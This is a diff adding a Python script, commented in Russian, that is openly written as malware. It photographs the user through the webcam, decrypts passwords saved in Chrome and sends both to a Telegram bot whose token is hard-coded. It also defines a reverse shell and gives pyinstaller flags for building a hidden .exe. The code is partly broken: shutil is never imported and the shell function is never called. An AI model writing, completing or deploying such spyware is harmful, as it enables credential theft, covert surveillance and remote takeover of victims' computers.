@@ -1,0 +1,59 @@
+import os
+import socket
+import subprocess
+import sqlite3
+import cv2
+import requests
+from win32crypt import CryptUnprotectData
+
+# Конфигурация
+BOT_TOKEN = '8323830671:AAHm99BRauq9XOTqZgPS9KurQpP_EscAvms'
+CHAT_ID = '-5249771325'
+
+def take_photo():
+    # Захват кадра с веб-камеры
+    cap = cv2.VideoCapture(0)
+    ret, frame = cap.read()
+    if ret:
+        cv2.imwrite('shot.jpg', frame)
+        # Отправка фото в ТГ
+        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
+        with open('shot.jpg', 'rb') as f:
+            requests.post(url, data={'chat_id': CHAT_ID}, files={'photo': f})
+    cap.release()
+    if os.path.exists('shot.jpg'): os.remove('shot.jpg')
+
+def steal_passwords():
+    # Путь к базе данных паролей Chrome
+    path = os.path.join(os.environ['LOCALAPPDATA'], 
+                        'Google\\Chrome\\User Data\\Default\\Login Data')
+    temp_db = "temp_login.db"
+    shutil.copyfile(path, temp_db)
+    
+    conn = sqlite3.connect(temp_db)
+    cursor = conn.cursor()
+    cursor.execute("SELECT action_url, username_value, password_value FROM logins")
+    
+    data = []
+    for url, user, password in cursor.fetchall():
+        dec_pass = CryptUnprotectData(password, None, None, None, 0)[1].decode()
+        data.append(f"URL: {url}\nUser: {user}\nPass: {dec_pass}\n")
+    
+    conn.close()
+    os.remove(temp_db)
+    # Отправка паролей
+    requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage", 
+                  data={'chat_id': CHAT_ID, 'text': "\n".join(data)[:4000]})
+
+# Основной функционал
+take_photo()
+steal_passwords()
+
+# Реверс шелл (как в первом скрипте)
+def connect(ip, port):
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    s.connect((ip, port))
+    os.dup2(s.fileno(), 0); os.dup2(s.fileno(), 1); os.dup2(s.fileno(), 2)
+    subprocess.call(["/bin/sh", "-i"])
+
+# Запуск: использовать pyinstaller --noconsole --onefile для создания .exe
